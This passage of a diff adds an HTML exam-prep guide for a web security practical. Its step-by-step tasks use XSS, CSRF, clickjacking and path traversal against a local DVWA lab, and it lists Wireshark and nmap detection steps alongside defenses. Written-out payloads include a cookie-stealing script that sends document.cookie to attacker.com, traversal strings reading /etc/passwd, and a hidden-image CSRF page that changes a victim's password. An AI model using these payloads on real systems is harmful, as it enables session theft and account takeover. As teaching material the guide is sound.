+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">View in Burp Suite to show the payload in HTTP request</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Burp Suite — Reflected XSS in GET request</div>
+                <pre><span class="kw">GET</span> /dvwa/vulnerabilities/xss_r/?name=<span class="hl"><span class="str">%3Cscript%3Ealert%28%27XSS%27%29%3C%2Fscript%3E</span></span> <span class="op">HTTP/1.1</span>
+<span class="attr">Host:</span> <span class="val">localhost</span>
+<span class="cmt">-- %3C = &lt;  %3E = &gt; — URL-encoded script tag visible in the request</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">4</div>
+            <div class="step-content">
+              <div class="step-title">Explain WHY it works to the examiner</div>
+              <div class="step-desc">The server takes the input and directly embeds it into the HTML response without sanitization. The browser receives the HTML and executes the embedded <code>&lt;script&gt;</code> tag as code.</div>
+            </div>
+          </div>
+        </div>
+        <div class="defense">
+          <div class="defense-title">✓ Defense / Solution</div>
+          <ul>
+            <li><strong>Output Encoding</strong> — encode <code>&lt;</code>, <code>&gt;</code>, <code>"</code>, <code>'</code>, <code>&amp;</code> before rendering in HTML. Use <code>htmlspecialchars()</code> in PHP.</li>
+            <li><strong>Content Security Policy (CSP)</strong> HTTP header — restricts which scripts can run</li>
+            <li>Example CSP header: <code>Content-Security-Policy: default-src 'self'</code></li>
+            <li><strong>Input Validation</strong> — reject HTML tags in input fields</li>
+          </ul>
+        </div>
+      </div>
+    </div>
+
+    <!-- Q6: Stored XSS -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge high">VERY LIKELY</span>
+        <div class="q-question">Task Q6 — Stored XSS: inject a persistent script into a comment field that executes for every visitor.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Go to DVWA → XSS (Stored) section</div>
+              <div class="step-desc">You will see a guest book / comment form with Name and Message fields. Security Level: Low. Whatever is posted gets stored in the database and shown to all visitors.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Inject XSS payload in the Message field</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Stored XSS Payload</div>
+                <pre><span class="cmt">-- In the Name field: type anything (e.g., "Vraj") --</span>
+<span class="cmt">-- In the Message field, type: --</span>
+<span class="hl"><span class="tag-c">&lt;script&gt;</span><span class="fn">alert</span>(<span class="str">'Stored XSS!'</span>)<span class="tag-c">&lt;/script&gt;</span></span>
+
+<span class="cmt">-- Cookie stealing variant (advanced, shows impact) --</span>
+<span class="tag-c">&lt;script&gt;</span><span class="fn">alert</span>(<span class="val">document.cookie</span>)<span class="tag-c">&lt;/script&gt;</span>
+
+<span class="cmt">-- If message field has max-length restriction --</span>
+<span class="cmt">-- Right-click the field → Inspect Element → change maxlength="50" to maxlength="500" --</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">Submit and reload the page</div>
+              <div class="step-desc">Click Sign Guestbook. The payload is now stored in the database. Every time anyone visits this page — the alert fires automatically. Reload the page to prove it persists.</div>
+              <div class="alert success"><span class="alert-icon">✓</span>The alert box fires immediately upon page load — even without any new input from the user. This demonstrates persistence. Show the examiner that reloading triggers it again.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">4</div>
+            <div class="step-content">
+              <div class="step-title">Explain the difference from Reflected XSS to examiner</div>
+              <div class="step-desc">Reflected XSS — script is in the URL/request, only affects whoever clicks that link. Stored XSS — script is in the database, affects EVERY user who visits the page. <strong>Stored XSS is far more dangerous.</strong></div>
+            </div>
+          </div>
+        </div>
+        <div class="defense">
+          <div class="defense-title">✓ Defense / Solution</div>
+          <ul>
+            <li><strong>Output Encoding</strong> when rendering stored data — <code>htmlspecialchars($data, ENT_QUOTES)</code></li>
+            <li><strong>Input Validation on storage</strong> — strip or reject HTML tags when saving to DB</li>
+            <li>Use a sanitization library like <strong>HTML Purifier</strong> for rich-text fields</li>
+            <li><strong>HttpOnly cookie flag</strong> — prevents JavaScript from reading cookies: <code>Set-Cookie: session=abc; HttpOnly</code></li>
+          </ul>
+        </div>
+      </div>
+    </div>
+
+    <!-- Q7: DOM XSS -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge med">LIKELY</span>
+        <div class="q-question">Task Q7 — DOM-based XSS: inject payload via URL fragment without it hitting the server.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Go to DVWA → XSS (DOM) section</div>
+              <div class="step-desc">This page has a language selector (dropdown). The URL will change to something like <code>/dvwa/vulnerabilities/xss_d/?default=English</code>. The page reads the URL parameter using JavaScript and writes it to the DOM — no server processing.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Inject directly in the URL bar</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>DOM XSS — URL-based injection</div>
+                <pre><span class="cmt">-- Modify the URL directly in the browser address bar --</span>
+<span class="hl">http://localhost/dvwa/vulnerabilities/xss_d/?default=<span class="tag-c">&lt;script&gt;</span>alert('DOM XSS')<span class="tag-c">&lt;/script&gt;</span></span>
+
+<span class="cmt">-- If angle brackets are filtered in URL, use hash/fragment trick --</span>
+<span class="hl">http://localhost/dvwa/vulnerabilities/xss_d/?default=English<span class="op">#</span><span class="tag-c">&lt;script&gt;</span>alert(1)<span class="tag-c">&lt;/script&gt;</span></span>
+
+<span class="cmt">-- OR select option injection --</span>
+<span class="str">English&lt;/option&gt;&lt;/select&gt;&lt;script&gt;alert('DOM')&lt;/script&gt;</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">Explain DOM XSS vs Server-side XSS</div>
+              <div class="step-desc">In DOM XSS, the payload never reaches the server at all. The vulnerable JavaScript in the page (e.g., <code>document.write()</code> or <code>innerHTML</code>) reads the URL and injects it into the DOM directly in the browser. Server logs will show nothing suspicious.</div>
+            </div>
+          </div>
+        </div>
+        <div class="defense">
+          <div class="defense-title">✓ Defense / Solution</div>
+          <ul>
+            <li>Avoid using <strong>dangerous sinks</strong> like <code>innerHTML</code>, <code>document.write()</code>, <code>eval()</code> with user-controlled data</li>
+            <li>Use <strong>textContent</strong> instead of <code>innerHTML</code> to insert user data into DOM</li>
+            <li>Sanitize URL parameters in JavaScript before using them in the DOM</li>
+            <li><strong>DOMPurify library</strong> for client-side HTML sanitization</li>
+          </ul>
+        </div>
+      </div>
+    </div>
+
+    <!-- Q8: Burp + Cookie stealing -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge med">LIKELY</span>
+        <div class="q-question">Task Q8 — Use Burp Suite to intercept and modify a request with an XSS payload. Show cookie stealing simulation.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Intercept request in Burp Proxy</div>
+              <div class="step-desc">Turn Intercept ON in Burp. Submit a normal form. When request is captured in Burp, right-click → Send to Repeater.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Modify the parameter with XSS payload in Repeater</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Burp Repeater — Modified Request</div>
+                <pre><span class="kw">GET</span> /dvwa/vulnerabilities/xss_r/?<span class="hl"><span class="fn">name</span><span class="op">=</span><span class="tag-c">&lt;script&gt;</span>alert(document.cookie)<span class="tag-c">&lt;/script&gt;</span></span> <span class="op">HTTP/1.1</span>
+<span class="attr">Host:</span> <span class="val">localhost</span>
+<span class="attr">Cookie:</span> <span class="val">PHPSESSID=abc123xyz; security=low</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">Click Send and view the Response</div>
+              <div class="step-desc">In the Response tab, you will see the HTML with the script tag embedded raw. Switch to the Render tab in Burp to see the alert pop up visually.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">4</div>
+            <div class="step-content">
+              <div class="step-title">Show cookie stealing concept</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Cookie Stealing XSS Payload</div>
+                <pre><span class="cmt">-- This sends victim's cookie to attacker's server --</span>
+<span class="hl"><span class="tag-c">&lt;script&gt;</span><span class="fn">document.location</span>=<span class="str">'http://attacker.com/steal?c='</span>+<span class="val">document.cookie</span><span class="tag-c">&lt;/script&gt;</span></span>
+<span class="cmt">-- In exam, alert(document.cookie) is sufficient to demonstrate the concept</span>
+<span class="cmt">-- Shows the examiner the session ID that could be stolen</span></pre>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+  <hr class="divider">
+
+  <!-- ===================== SECTION 3: WIRESHARK ===================== -->
+  <div class="section" id="wireshark">
+    <div class="section-header">
+      <div class="section-icon ws">🔵</div>
+      <div class="section-meta">
+        <div class="section-label">Section 03</div>
+        <div class="section-title">Wireshark Attack Detection</div>
+      </div>
+      <span class="chip chip-teal">1 Task Guaranteed</span>
+    </div>
+
+    <div class="alert info"><span class="alert-icon">ℹ</span><div><strong>Workflow for ALL Wireshark tasks:</strong> Open Wireshark → Select the network interface (usually <strong>loopback lo</strong> for localhost) → Start capture → Perform the attack (or open the given .pcap) → Apply display filters → Right-click packet → Follow HTTP Stream to see the full payload clearly.</div></div>
+
+    <!-- Essential Filters -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge high">MUST KNOW</span>
+        <div class="q-question">Master Filter Reference — Essential Wireshark display filters for the exam.</div>
+      </div>
+      <div class="q-body">
+        <div class="filter-grid">
+          <div class="filter-card">
+            <div class="filter-name">All HTTP Traffic</div>
+            <div class="filter-val">http</div>
+            <div class="filter-desc">Shows all HTTP requests and responses</div>
+          </div>
+          <div class="filter-card">
+            <div class="filter-name">HTTP POST only</div>
+            <div class="filter-val">http.request.method == "POST"</div>
+            <div class="filter-desc">Login attempts, form submissions</div>
+          </div>
+          <div class="filter-card">
+            <div class="filter-name">HTTP GET only</div>
+            <div class="filter-val">http.request.method == "GET"</div>
+            <div class="filter-desc">URL-based injections</div>
+          </div>
+          <div class="filter-card">
+            <div class="filter-name">Specific IP traffic</div>
+            <div class="filter-val">ip.addr == 192.168.1.1</div>
+            <div class="filter-desc">Filter by source or dest IP</div>
+          </div>
+          <div class="filter-card">
+            <div class="filter-name">TCP SYN packets</div>
+            <div class="filter-val">tcp.flags.syn==1 && tcp.flags.ack==0</div>
+            <div class="filter-desc">Detect port scanning</div>
+          </div>
+          <div class="filter-card">
+            <div class="filter-name">SQLi keyword search</div>
+            <div class="filter-val">http contains "UNION"</div>
+            <div class="filter-desc">Find SQL injection in traffic</div>
+          </div>
+          <div class="filter-card">
+            <div class="filter-name">XSS keyword search</div>
+            <div class="filter-val">http contains "script"</div>
+            <div class="filter-desc">Find XSS payloads in traffic</div>
+          </div>
+          <div class="filter-card">
+            <div class="filter-name">DNS queries</div>
+            <div class="filter-val">dns</div>
+            <div class="filter-desc">Domain resolution activity</div>
+          </div>
+          <div class="filter-card">
+            <div class="filter-name">Specific port</div>
+            <div class="filter-val">tcp.port == 80</div>
+            <div class="filter-desc">Traffic on HTTP port 80</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Q9: Detect SQLi in Wireshark -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge high">VERY LIKELY</span>
+        <div class="q-question">Task Q9 — Detect SQL injection in HTTP network traffic using Wireshark.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Start Wireshark capture on loopback interface</div>
+              <div class="step-desc">Open Wireshark → Double-click <strong>Loopback: lo</strong> (or <strong>Adapter for loopback traffic capture</strong> on Windows) → Capture starts. This captures all local traffic including XAMPP.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Perform the SQL injection attack in DVWA simultaneously</div>
+              <div class="step-desc">Go to DVWA SQLi page and inject: <code>1 UNION SELECT user, password FROM users--</code>. This generates HTTP traffic that Wireshark will capture.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">Apply display filters to isolate the attack</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Wireshark Filters for SQLi Detection</div>
+                <pre><span class="cmt">-- Filter 1: Show all HTTP traffic --</span>
+<span class="hl"><span class="fn">http</span></span>
+
+<span class="cmt">-- Filter 2: Find packets containing UNION (SQLi signature) --</span>
+<span class="hl"><span class="fn">http contains </span><span class="str">"UNION"</span></span>
+
+<span class="cmt">-- Filter 3: Find packets containing SQL keywords --</span>
+<span class="hl"><span class="fn">http contains </span><span class="str">"SELECT"</span></span>
+
+<span class="cmt">-- Filter 4: Combine keywords --</span>
+<span class="fn">http contains </span><span class="str">"OR 1=1"</span>
+<span class="fn">http contains </span><span class="str">"information_schema"</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">4</div>
+            <div class="step-content">
+              <div class="step-title">Follow HTTP Stream to see full payload</div>
+              <div class="step-desc">Right-click on the suspicious GET/POST packet → <strong>Follow → HTTP Stream</strong>. A new window opens showing the complete request with the SQL payload clearly visible in the URL or POST body. Point this out to the examiner as the attack evidence.</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>HTTP Stream — What you will see</div>
+                <pre><span class="kw">GET</span> /dvwa/vulnerabilities/sqli/?id=<span class="hl"><span class="str">1+UNION+SELECT+user%2Cpassword+FROM+users--</span></span>&Submit=Submit <span class="op">HTTP/1.1</span>
+<span class="attr">Host:</span> <span class="val">127.0.0.1</span>
+<span class="attr">Cookie:</span> <span class="val">PHPSESSID=...; security=low</span>
+
+<span class="cmt">-- The URL-encoded UNION SELECT is clearly visible here</span>
+<span class="cmt">-- %2C = comma,  + = space  (URL encoding)</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">5</div>
+            <div class="step-content">
+              <div class="step-title">Analyze the Response (shows data was stolen)</div>
+              <div class="step-desc">Scroll down in the HTTP Stream to the Response section. You will see the stolen usernames and password hashes in the HTML — this proves the attack succeeded. Show both the malicious request AND the leaked data in the response.</div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Q10: XSS in Wireshark -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge med">LIKELY</span>
+        <div class="q-question">Task Q10 — Capture and identify XSS attack payload in Wireshark HTTP traffic.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Start Wireshark, then perform Reflected XSS in DVWA</div>
+              <div class="step-desc">Start capture → Go to DVWA XSS (Reflected) → Inject <code>&lt;script&gt;alert('XSS')&lt;/script&gt;</code> → Submit. Wireshark captures the traffic.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Apply filter to detect the XSS payload</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Wireshark Filters for XSS Detection</div>
+                <pre><span class="cmt">-- Find packets containing "script" keyword --</span>
+<span class="hl"><span class="fn">http contains </span><span class="str">"script"</span></span>
+
+<span class="cmt">-- Find packets with alert keyword (XSS signature) --</span>
+<span class="hl"><span class="fn">http contains </span><span class="str">"alert"</span></span>
+
+<span class="cmt">-- What you'll see in the URL --</span>
+<span class="cmt">-- name=%3Cscript%3Ealert%28%27XSS%27%29%3C%2Fscript%3E</span>
+<span class="cmt">-- %3C=&lt; %3E=&gt; %28=( %29=) (URL encoding)</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">Follow HTTP Stream and show the examiner</div>
+              <div class="step-desc">Right-click packet → Follow HTTP Stream. In the request, the XSS payload will be URL-encoded in the GET parameter. In the response HTML, the script tag will appear <strong>decoded and raw</strong> inside the HTML body — showing it would execute in the victim's browser.</div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Q11: Port Scan -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge med">LIKELY</span>
+        <div class="q-question">Task Q11 — Detect a port scan (SYN scan) in Wireshark. Identify scanning IP, target ports, and SYN packet pattern.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Start Wireshark capture, then run Nmap scan (if required to generate traffic)</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Nmap Command (run in CMD/Terminal)</div>
+                <pre><span class="cmt">-- Basic SYN scan on localhost --</span>
+<span class="hl">nmap -sS 127.0.0.1</span>
+
+<span class="cmt">-- Full port range scan --</span>
+nmap -sS -p 1-1000 127.0.0.1
+
+<span class="cmt">-- Service version detection scan --</span>
+nmap -sV 127.0.0.1</pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Detect the port scan in Wireshark</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Wireshark Filters for Port Scan Detection</div>
+                <pre><span class="cmt">-- Filter 1: Show only SYN packets (no ACK) = port scan pattern --</span>
+<span class="hl"><span class="fn">tcp.flags.syn </span><span class="op">== 1</span> <span class="kw">&&</span> <span class="fn">tcp.flags.ack </span><span class="op">== 0</span></span>
+
+<span class="cmt">-- Filter 2: See all TCP traffic from scanning host --</span>
+<span class="fn">ip.src </span><span class="op">==</span> <span class="val">127.0.0.1</span> <span class="kw">&&</span> <span class="fn">tcp.flags.syn </span><span class="op">== 1</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">Explain what you see to the examiner</div>
+              <div class="step-desc">You will see hundreds of SYN packets going to different port numbers (22, 23, 25, 80, 443...) in rapid succession — all from the same source IP. This is the signature of a port scan. A port scan is the first step in a cyber attack — gathering information about open services.</div>
+              <div class="alert warn"><span class="alert-icon">⚡</span><strong>Key observation to tell examiner:</strong> In a legitimate connection you see SYN → SYN-ACK → ACK (three-way handshake). In a port scan you see SYN → RST/no response for most ports — the scanner never completes the handshake. This is how Wireshark identifies it.</div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Q12: Brute Force -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge med">HIGH CHANCE</span>
+        <div class="q-question">Task Q12 — Detect a brute-force login attack from packet capture. Identify repeated POST requests.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Perform a brute force attack in DVWA (to generate traffic)</div>
+              <div class="step-desc">In DVWA → Brute Force page, use Burp Suite Intruder to send multiple login requests with different passwords rapidly — or just manually submit wrong passwords multiple times.</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Detect in Wireshark with filters</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Wireshark — Brute Force Detection</div>
+                <pre><span class="cmt">-- Filter to see repeated POST login attempts --</span>
+<span class="hl"><span class="fn">http.request.method </span><span class="op">==</span> <span class="str">"POST"</span></span>
+
+<span class="cmt">-- Filter for GET-based brute force (DVWA brute force uses GET) --</span>
+<span class="hl"><span class="fn">http.request.uri contains </span><span class="str">"brute"</span></span>
+
+<span class="cmt">-- Filter for specific destination --</span>
+<span class="fn">http.host </span><span class="op">==</span> <span class="str">"localhost"</span> <span class="kw">&&</span> <span class="fn">http.request.method </span><span class="op">==</span> <span class="str">"GET"</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">Read Wireshark Statistics to show brute force pattern</div>
+              <div class="step-desc">Go to Wireshark menu → <strong>Statistics → HTTP → Requests</strong>. This shows a list of all requests. You can visually see the same URL being hit dozens of times in rapid succession with different password values — the brute force signature.</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>What brute force looks like in HTTP Stream</div>
+                <pre><span class="cmt">-- Packet 1: --</span>
+<span class="kw">GET</span> /dvwa/brute/?username=admin&<span class="hl"><span class="fn">password=</span><span class="str">password1</span></span>&Login=Login
+
+<span class="cmt">-- Packet 2 (milliseconds later): --</span>
+<span class="kw">GET</span> /dvwa/brute/?username=admin&<span class="hl"><span class="fn">password=</span><span class="str">password2</span></span>&Login=Login
+
+<span class="cmt">-- Packet 3 (milliseconds later): --</span>
+<span class="kw">GET</span> /dvwa/brute/?username=admin&<span class="hl"><span class="fn">password=</span><span class="str">123456</span></span>&Login=Login
+<span class="cmt">-- Same URL, same username, different password every time = brute force</span></pre>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+  <hr class="divider">
+
+  <!-- ===================== SECTION 4: OTHER ATTACKS ===================== -->
+  <div class="section" id="other">
+    <div class="section-header">
+      <div class="section-icon other">🟣</div>
+      <div class="section-meta">
+        <div class="section-label">Section 04</div>
+        <div class="section-title">Other PortSwigger Attacks</div>
+      </div>
+      <span class="chip chip-purple">Backup Preparation</span>
+    </div>
+
+    <!-- CSRF -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge med">POSSIBLE</span>
+        <div class="q-question">Task Q13 — CSRF: Forge a malicious HTML page that performs a state-changing request on behalf of a logged-in victim.</div>
+      </div>
+      <div class="q-body">
+        <div class="alert info"><span class="alert-icon">ℹ</span><strong>What is CSRF?</strong> Cross-Site Request Forgery tricks an authenticated user's browser into making unintended requests to a web app they're logged into. The server sees the request as legitimate because it carries the victim's session cookie.</div>
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Go to DVWA → CSRF section. Observe the change password form.</div>
+              <div class="step-desc">The form changes the user's password. Note the GET parameters: <code>?password_new=X&password_conf=X&Change=Change</code></div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Create a malicious HTML page on XAMPP</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>CSRF Attack Page — save as evil.html in C:/xampp/htdocs/</div>
+                <pre><span class="tag-c">&lt;html&gt;</span>
+<span class="tag-c">&lt;body&gt;</span>
+  <span class="tag-c">&lt;h1&gt;</span>You won a prize! Click below to claim.<span class="tag-c">&lt;/h1&gt;</span>
+  <span class="cmt">&lt;!-- This hidden image auto-sends the CSRF request --&gt;</span>
+  <span class="hl"><span class="tag-c">&lt;img</span> <span class="attr">src=</span><span class="str">"http://localhost/dvwa/vulnerabilities/csrf/?password_new=hacked&amp;password_conf=hacked&amp;Change=Change"</span> <span class="attr">width=</span><span class="str">"0"</span> <span class="attr">height=</span><span class="str">"0"</span><span class="tag-c">&gt;</span></span>
+<span class="tag-c">&lt;/body&gt;</span>
+<span class="tag-c">&lt;/html&gt;</span>
+
+<span class="cmt">// When victim (logged into DVWA) visits evil.html,
+// browser auto-loads the img src URL
+// = automatically sends password change request
+// = victim's password changed to "hacked"</span></pre>
+              </div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <div class="step-content">
+              <div class="step-title">Open evil.html in browser while logged into DVWA</div>
+              <div class="step-desc">Visit <code>http://localhost/evil.html</code>. Then go back to DVWA and try logging in with old password — it will fail. The CSRF attack silently changed the password to "hacked".</div>
+            </div>
+          </div>
+        </div>
+        <div class="defense">
+          <div class="defense-title">✓ Defense / Solution</div>
+          <ul>
+            <li><strong>CSRF Tokens</strong> — embed a random secret token in every form; verify it on the server</li>
+            <li><strong>SameSite Cookie attribute</strong> — <code>Set-Cookie: session=abc; SameSite=Strict</code></li>
+            <li><strong>Referer/Origin header validation</strong> — verify requests come from the same domain</li>
+          </ul>
+        </div>
+      </div>
+    </div>
+
+    <!-- Clickjacking -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge med">POSSIBLE</span>
+        <div class="q-question">Task Q15 — Clickjacking: embed a vulnerable page in an iframe with an invisible overlay to trick user clicks.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Create the clickjacking HTML page</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Clickjacking — save as clickjack.html</div>
+                <pre><span class="tag-c">&lt;html&gt;</span>
+<span class="tag-c">&lt;head&gt;</span>
+<span class="tag-c">&lt;style&gt;</span>
+  <span class="fn">.overlay</span> { <span class="attr">position:</span> <span class="val">absolute</span>; <span class="attr">top:</span> <span class="val">100px</span>; <span class="attr">left:</span> <span class="val">50px</span>; <span class="attr">z-index:</span> <span class="val">10</span>; <span class="attr">cursor:</span> <span class="val">pointer</span>; }
+  <span class="fn">iframe</span> { <span class="attr">opacity:</span> <span class="val">0.3</span>; <span class="attr">position:</span> <span class="val">absolute</span>; <span class="attr">top:</span><span class="val">0</span>; <span class="attr">left:</span><span class="val">0</span>; <span class="attr">z-index:</span> <span class="val">5</span>; }
+<span class="tag-c">&lt;/style&gt;</span>
+<span class="tag-c">&lt;/head&gt;</span>
+<span class="tag-c">&lt;body&gt;</span>
+  <span class="cmt">&lt;!-- Innocent-looking button user thinks they're clicking --&gt;</span>
+  <span class="tag-c">&lt;div</span> <span class="attr">class=</span><span class="str">"overlay"</span><span class="tag-c">&gt;&lt;button&gt;</span>Click here to claim your reward!<span class="tag-c">&lt;/button&gt;&lt;/div&gt;</span>
+
+  <span class="cmt">&lt;!-- Real DVWA delete button hidden underneath --&gt;</span>
+  <span class="hl"><span class="tag-c">&lt;iframe</span> <span class="attr">src=</span><span class="str">"http://localhost/dvwa/"</span> <span class="attr">width=</span><span class="str">"500"</span> <span class="attr">height=</span><span class="str">"300"</span><span class="tag-c">&gt;&lt;/iframe&gt;</span></span>
+<span class="tag-c">&lt;/body&gt;</span>
+<span class="tag-c">&lt;/html&gt;</span></pre>
+              </div>
+            </div>
+          </div>
+        </div>
+        <div class="defense">
+          <div class="defense-title">✓ Defense / Solution</div>
+          <ul>
+            <li><strong>X-Frame-Options</strong> HTTP header: <code>X-Frame-Options: DENY</code> — prevents any site from embedding your page in an iframe</li>
+            <li><strong>CSP frame-ancestors</strong>: <code>Content-Security-Policy: frame-ancestors 'none'</code></li>
+            <li><strong>Frame-busting JavaScript</strong>: <code>if (top !== self) top.location = self.location;</code></li>
+          </ul>
+        </div>
+      </div>
+    </div>
+
+    <!-- Path Traversal -->
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge med">POSSIBLE</span>
+        <div class="q-question">Task Q16 — Path traversal: access files outside web root by manipulating file path parameters.</div>
+      </div>
+      <div class="q-body">
+        <div class="steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <div class="step-content">
+              <div class="step-title">Go to DVWA → File Inclusion section</div>
+            </div>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <div class="step-content">
+              <div class="step-title">Traverse to sensitive files using ../ notation</div>
+              <div class="code-block">
+                <div class="code-label"><div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>Path Traversal Payloads</div>
+                <pre><span class="cmt">-- In the URL, modify the page parameter --</span>
+<span class="cmt">-- Original URL: ?page=file1.php --</span>
+
+<span class="cmt">-- Linux: access /etc/passwd --</span>
+<span class="hl">?page=../../../../etc/passwd</span>
+
+<span class="cmt">-- Windows XAMPP: access win.ini --</span>
+<span class="hl">?page=..\..\..\..\windows\win.ini</span>
+
+<span class="cmt">-- XAMPP config file --</span>
+?page=..\..\..\..\xampp\apache\conf\httpd.conf
+
+<span class="cmt">-- Use Burp Repeater to modify and send cleanly --</span></pre>
+              </div>
+            </div>
+          </div>
+        </div>
+        <div class="defense">
+          <div class="defense-title">✓ Defense / Solution</div>
+          <ul>
+            <li><strong>Whitelist allowed files</strong> — only allow known filenames, never pass user input directly to filesystem functions</li>
+            <li><strong>realpath() validation</strong> — <code>realpath($file)</code> resolves <code>../</code> and then check if result starts with the allowed base directory</li>
+            <li><strong>Disable allow_url_include</strong> in php.ini</li>
+          </ul>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <hr class="divider">
+
+  <!-- ===================== SECTION 5: VIVA ===================== -->
+  <div class="section" id="viva">
+    <div class="section-header">
+      <div class="section-icon viva">🟢</div>
+      <div class="section-meta">
+        <div class="section-label">Section 05</div>
